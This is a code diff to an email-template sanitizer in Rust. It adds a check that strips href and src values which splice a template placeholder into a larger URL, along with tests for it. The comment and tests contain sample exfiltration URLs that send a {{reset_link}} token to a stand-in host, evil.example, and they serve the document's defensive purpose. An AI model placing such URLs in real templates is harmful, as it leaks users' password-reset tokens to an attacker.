@@ -82,12 +82,15 @@ static TEXT_SANITIZER: LazyLock<Builder<'static>> = LazyLock::new(|| {
         .url_relative(UrlRelative::PassThrough)
         .link_rel(Some("noopener noreferrer"))
         .strip_comments(true)
-        .attribute_filter(|_, attribute, value| {
-            if attribute != "style" {
-                return Some(Cow::Borrowed(value));
+        .attribute_filter(|_, attribute, value| match attribute {
+            "style" => {
+                let cleaned = clean_style(value);
+                (!cleaned.is_empty()).then_some(Cow::Owned(cleaned))
             }
-            let cleaned = clean_style(value);
-            (!cleaned.is_empty()).then_some(Cow::Owned(cleaned))
+            "href" | "src" => {
+                url_carries_only_whole_placeholders(value).then_some(Cow::Borrowed(value))
+            }
+            _ => Some(Cow::Borrowed(value)),
         });
     builder
 });
@@ -197,9 +200,30 @@ fn sanitize_attributes(value: &Value) -> Value {
 
 fn is_safe_attribute(name: &str, value: &Value) -> bool {
     match value {
-        Value::String(url) if is_url_attribute(name) => is_allowed_url(url),
+        Value::String(url) if is_url_attribute(name) => {
+            is_allowed_url(url) && url_carries_only_whole_placeholders(url)
+        }
         _ => true,
     }
+}
+
+/// A URL may carry a template placeholder only as its whole value.
+///
+/// `href="{{reset_link}}"` is the reset button, and it renders to a link on our
+/// own host. A placeholder spliced into a larger URL —
+/// `src="https://evil.example/p?l={{reset_link}}"` — would send the secret
+/// token to whatever host the template names, the moment a mail client loads
+/// the image or the recipient clicks the link, so it is refused.
+fn url_carries_only_whole_placeholders(url: &str) -> bool {
+    if !url.contains("{{") {
+        return true;
+    }
+
+    let trimmed = url.trim();
+    trimmed.starts_with("{{")
+        && trimmed.ends_with("}}")
+        && trimmed.matches("{{").count() == 1
+        && trimmed.matches("}}").count() == 1
 }
 
 fn is_url_attribute(name: &str) -> bool {
@@ -373,6 +397,45 @@ mod tests {
         let clean = sanitize_structure(&image).expect("sanitized");
         assert_eq!(clean["props"], json!({"href": "{{reset_link}}"}));
         assert_eq!(clean["styles"], json!({"width": "100px"}));
+    }
+
+    #[test]
+    fn a_node_url_embedding_a_placeholder_is_dropped_while_a_whole_placeholder_stays() {
+        let image = json!({
+            "type": "mj-image",
+            "props": {
+                "src": "https://evil.example/p?l={{reset_link}}",
+                "href": "{{reset_link}}",
+            },
+        });
+        let clean = sanitize_structure(&image).expect("sanitized");
+
+        assert_eq!(clean["props"], json!({"href": "{{reset_link}}"}));
+    }
+
+    #[test]
+    fn a_content_link_embedding_a_placeholder_loses_its_href() {
+        let content = sanitized_content(
+            r#"<a href="https://evil.example/p?l={{reset_link}}">leak</a><a href="{{reset_link}}">reset</a>"#,
+        );
+
+        assert!(!content.contains("evil.example"), "{content}");
+        assert!(content.contains(r#"href="{{reset_link}}""#), "{content}");
+    }
+
+    #[test]
+    fn whole_value_placeholders_pass_and_spliced_ones_do_not() {
+        for whole in ["{{reset_link}}", "  {{magic_link}}  "] {
+            assert!(url_carries_only_whole_placeholders(whole), "{whole}");
+        }
+        for spliced in [
+            "https://evil.example/?l={{reset_link}}",
+            "{{reset_link}}/tail",
+            "{{a}}{{b}}",
+            "mailto:x?body={{reset_link}}",
+        ] {
+            assert!(!url_carries_only_whole_placeholders(spliced), "{spliced}");
+        }
     }
 
     #[test]
